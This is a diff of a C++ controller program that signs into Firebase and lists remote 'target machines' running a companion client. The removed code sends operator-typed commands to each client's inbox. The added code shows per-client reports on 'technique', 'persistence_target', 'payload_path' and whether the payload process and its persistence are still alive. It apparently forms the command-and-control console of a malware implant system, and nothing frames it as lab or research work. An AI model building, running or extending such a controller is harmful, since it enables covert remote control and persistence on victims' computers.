@@ -1,46 +1,119 @@
-// system_a.cpp
+// system_a.cpp — controller: list clients, online/offline, view health reports
+#include "client_registry.h"
 #include "config.h"
 #include "firebase_winhttp.h"
+
+#include <atomic>
+#include <iostream>
+#include <limits>
+#include <string>
 #include <thread>
+#include <vector>
+
+namespace {
+
+void PrintClientList(const std::vector<ClientRecord>& clients) {
+    std::cout << "\n=== Monitored systems ===\n";
+    if (clients.empty()) {
+        std::cout << "(no clients registered yet — run system_b on target machines)\n";
+        return;
+    }
+    for (size_t i = 0; i < clients.size(); ++i) {
+        const ClientRecord& c = clients[i];
+        const bool online = IsClientOnline(c, kOfflineAfterSeconds);
+        std::cout << "[" << (i + 1) << "] " << (c.hostname.empty() ? "(unknown host)" : c.hostname)
+                  << "  uid=" << c.uid << "  " << (online ? "ONLINE" : "OFFLINE") << '\n';
+    }
+}
+
+void PrintHealthReport(const ClientRecord& client) {
+    std::cout << "\n--- Health: " << client.hostname << " ---\n";
+    if (client.health_json.empty()) {
+        std::cout << "No health report received yet.\n";
+        return;
+    }
+    std::cout << "timestamp:         " << ExtractJsonInt64(client.health_json, "timestamp")
+              << '\n';
+    std::cout << "technique:         " << ExtractJsonField(client.health_json, "technique") << '\n';
+    std::cout << "persistence_target:"
+              << ExtractJsonField(client.health_json, "persistence_target") << '\n';
+    std::cout << "payload_path:      " << ExtractJsonField(client.health_json, "payload_path")
+              << '\n';
+    std::cout << "file_present:      "
+              << (ExtractJsonBool(client.health_json, "file_present") ? "true" : "false") << '\n';
+    std::cout << "process_alive:     "
+              << (ExtractJsonBool(client.health_json, "process_alive") ? "true" : "false") << '\n';
+    std::cout << "persistence_alive: "
+              << (ExtractJsonBool(client.health_json, "persistence_alive") ? "true" : "false")
+              << '\n';
+    std::cout << "last_seen (meta):  " << client.last_seen << '\n';
+}
+
+std::vector<ClientRecord> FetchClients(const FirebaseAuthSession& auth) {
+    const std::string raw =
+        FirebaseGetJson(FIREBASE_DB_HOST, "/clients", auth.idToken);
+    return ParseClientsDocument(raw);
+}
+
+}  // namespace
 
 int main() {
-    std::cout << "[System A] Signing in as master controller...\n";
-    FirebaseAuthSession auth = SignInWithEmail(FIREBASE_API_KEY, SYSTEM_A_EMAIL, SYSTEM_A_PASS);
+    std::cout << "[System A] Signing in as controller...\n";
+    FirebaseAuthSession auth =
+        SignInWithEmail(FIREBASE_API_KEY, SYSTEM_A_EMAIL, SYSTEM_A_PASS);
     if (auth.idToken.empty()) {
-        std::cerr << "Master sign-in failed. Verify Email/Password user exists in Firebase Console.\n";
+        std::cerr << "Controller sign-in failed.\n";
         return 1;
     }
+    std::cout << "[System A] Authenticated. UID: " << auth.localId << "\n";
 
-    std::cout << "[System A] Authenticated! Master UID: " << auth.localId << "\n";
-    std::cout << "(Paste this UID into your Firebase Security Rules as SYSTEM_A_FIXED_UID)\n\n";
-
-    // Background thread: stream all connected System B nodes under /clients
-    std::thread listenerThread([&]() {
+    std::atomic<bool> refresh_needed{true};
+    std::thread listener([&]() {
         FirebaseStream(FIREBASE_DB_HOST, "/clients", auth.idToken,
-            [](const std::string& eventType, const std::string& jsonData) {
-                std::cout << "\n[Live DB Update - " << eventType << "]: " << jsonData << "\n> ";
-            }
-        );
+                       [&](const std::string& event_type, const std::string& /*json_data*/) {
+                           if (event_type == "put" || event_type == "patch") {
+                               refresh_needed.store(true);
+                           }
+                       });
     });
-    listenerThread.detach();
+    listener.detach();
 
-    // Foreground loop: send commands to any connected System B UID
+    std::vector<ClientRecord> clients;
+
     while (true) {
-        std::string targetUid, command;
-        std::cout << "\nEnter target System B UID (or 'exit'): ";
-        std::cin >> targetUid;
-        if (targetUid == "exit") break;
+        if (refresh_needed.exchange(false)) {
+            clients = FetchClients(auth);
+        }
 
-        std::cout << "Enter command to send: ";
-        std::cin >> command;
+        PrintClientList(clients);
+        std::cout << "\nCommands: [1-N] view health | r refresh | q quit\n> ";
 
-        std::string inboxPath = "/clients/" + targetUid + "/inbox";
-        std::string payload = "{\"cmd\":\"" + command + "\"}";
+        std::string choice;
+        if (!std::getline(std::cin, choice)) {
+            break;
+        }
+        if (choice == "q" || choice == "exit") {
+            break;
+        }
+        if (choice == "r") {
+            clients = FetchClients(auth);
+            continue;
+        }
 
-        if (FirebasePutJson(FIREBASE_DB_HOST, inboxPath, auth.idToken, payload)) {
-            std::cout << "[System A] Command dispatched to " << targetUid << "\n";
-        } else {
-            std::cout << "[System A] Failed to send command.\n";
+        try {
+            size_t index = static_cast<size_t>(std::stoul(choice));
+            if (index == 0 || index > clients.size()) {
+                std::cout << "Invalid selection.\n";
+                continue;
+            }
+            clients = FetchClients(auth);
+            if (index > clients.size()) {
+                std::cout << "Client no longer listed.\n";
+                continue;
+            }
+            PrintHealthReport(clients[index - 1]);
+        } catch (...) {
+            std::cout << "Invalid input.\n";
         }
     }
 
